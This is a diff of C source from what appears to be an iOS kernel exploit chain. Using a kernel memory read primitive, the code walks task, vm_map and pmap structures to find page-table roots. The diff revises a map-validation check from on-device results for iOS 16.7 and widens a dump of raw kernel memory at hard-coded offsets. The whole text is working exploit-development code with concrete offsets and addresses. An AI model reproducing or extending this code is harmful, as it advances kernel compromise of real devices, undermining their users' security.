@@ -126,23 +126,33 @@ static uint64_t ds_resolve_task(const ds_branch *branch, uint64_t self_proc, uin
 // over their candidate lists and each pair is accepted only when two KERNEL-ENFORCED
 // invariants hold:
 //   1. vm_map self-identification (vm_map.h:207-212 + vm_map.h:566-571): the map's
-//      hdr.links must look like a real user map — links.start (min_offset, map+0x20)
-//      == 0 (vm_map_create gives user maps min_offset 0), links.end (max_offset,
-//      map+0x28) nonzero, > start, and inside the user half (< 2^56; user VAs on
-//      16K iOS end around 0x7FFC0000000). A wrong task.map offset cannot satisfy
-//      this by luck.
+//      hdr.links must look like a real user map. Round 52 device ground truth
+//      (DarkSwordLog.txt 16.7.16/A11): the map at task+0x28 is REAL (sibling tasks
+//      show sequential task_uniqueid at +0x20 and adjacent vm_map-zone pointers at
+//      +0x28), its hdr.links.prev/next at +0x10/+0x18 are kernel-heap entry pointers,
+//      nentries at +0x30 = 409 — but links.start is 0x100b74000, NOT 0: iOS 16 16K
+//      user maps carry a raised min_offset (the low VA window is excluded for the
+//      shared cache), so `start == 0` is wrong on-device and never gates the pmap
+//      scan. The map is instead self-identified by what stays kernel-enforced:
+//      prev/next are kernel pointers, start < end, both in the user half (< 2^56).
+//      A task struct read as a map fails this (its "end" slot holds a kernel
+//      pointer, e.g. 0xffffffdc08110f40 → top byte 0xff ≠ 0).
 //   2. The (tte, ttep) root-pair geometry of struct pmap (pmap.h:326-331) with
 //      ttep == ml_static_vtop(tte) (pmap.c:2918, verified in xnu-8792.81.2).
 // Every read that goes into the decision is logged, so a device log pinpoints the
 // exact hop that fails (the old silent `continue` cost a whole device round-trip).
 
 static bool ds_user_map_links_ok(uint64_t map) {
+    const uint64_t prev  = ds_read_or_zero(map + 0x10);   // hdr.links.prev
+    const uint64_t next  = ds_read_or_zero(map + 0x18);   // hdr.links.next
     const uint64_t start = ds_read_or_zero(map + 0x20);   // hdr.links.start (min_offset)
     const uint64_t end   = ds_read_or_zero(map + 0x28);   // hdr.links.end (max_offset)
-    DS_LOG("chain: map %#llx links start %#llx end %#llx",
-           (unsigned long long)map, (unsigned long long)start, (unsigned long long)end);
-    if (start != 0 || end == 0 || end <= start) { return false; }
-    if ((end >> 56) != 0) { return false; }               // user half only
+    DS_LOG("chain: map %#llx links prev %#llx next %#llx start %#llx end %#llx",
+           (unsigned long long)map, (unsigned long long)prev, (unsigned long long)next,
+           (unsigned long long)start, (unsigned long long)end);
+    if (!ds_kaddr_plausible(prev) || !ds_kaddr_plausible(next)) { return false; }
+    if (start >= end || end == 0) { return false; }
+    if ((start >> 56) != 0 || (end >> 56) != 0) { return false; }   // user half only
     return true;
 }
 
@@ -199,18 +209,26 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
                    (unsigned long long)pmap, why);
         }
     }
-    // Round-51 telemetry: dump the first plausible map's links neighbourhood so the
-    // device log carries the raw ground truth (prev/next/start/end/nentries).
+    // Round-51/52 telemetry: dump the first plausible map's header neighbourhood so
+    // the device log carries the raw ground truth — links, bounds, nentries, and the
+    // pmap-candidate window (+0x38..+0x60) in case every pmap offset is still wrong.
     for (size_t m = 0; m < ds_task_map_count; m++) {
         const uint64_t map = ds_read_or_zero(task + ds_task_map_candidates[m]);
         if (!ds_kaddr_plausible(map)) { continue; }
-        DS_LOG_ERR("chain: MAP DUMP %#llx +0x10 %#llx +0x18 %#llx +0x20 %#llx +0x28 %#llx +0x30 %#llx",
+        DS_LOG_ERR("chain: MAP DUMP %#llx +0x10 %#llx +0x18 %#llx +0x20 %#llx +0x28 %#llx "
+                   "+0x30 %#llx +0x38 %#llx +0x40 %#llx +0x48 %#llx +0x50 %#llx +0x58 %#llx +0x60 %#llx",
                    (unsigned long long)map,
                    (unsigned long long)ds_read_or_zero(map + 0x10),
                    (unsigned long long)ds_read_or_zero(map + 0x18),
                    (unsigned long long)ds_read_or_zero(map + 0x20),
                    (unsigned long long)ds_read_or_zero(map + 0x28),
-                   (unsigned long long)ds_read_or_zero(map + 0x30));
+                   (unsigned long long)ds_read_or_zero(map + 0x30),
+                   (unsigned long long)ds_read_or_zero(map + 0x38),
+                   (unsigned long long)ds_read_or_zero(map + 0x40),
+                   (unsigned long long)ds_read_or_zero(map + 0x48),
+                   (unsigned long long)ds_read_or_zero(map + 0x50),
+                   (unsigned long long)ds_read_or_zero(map + 0x58),
+                   (unsigned long long)ds_read_or_zero(map + 0x60));
         break;
     }
     DS_LOG_ERR("chain: no (task.map, map.pmap) candidate pair produced a consistent root pair");
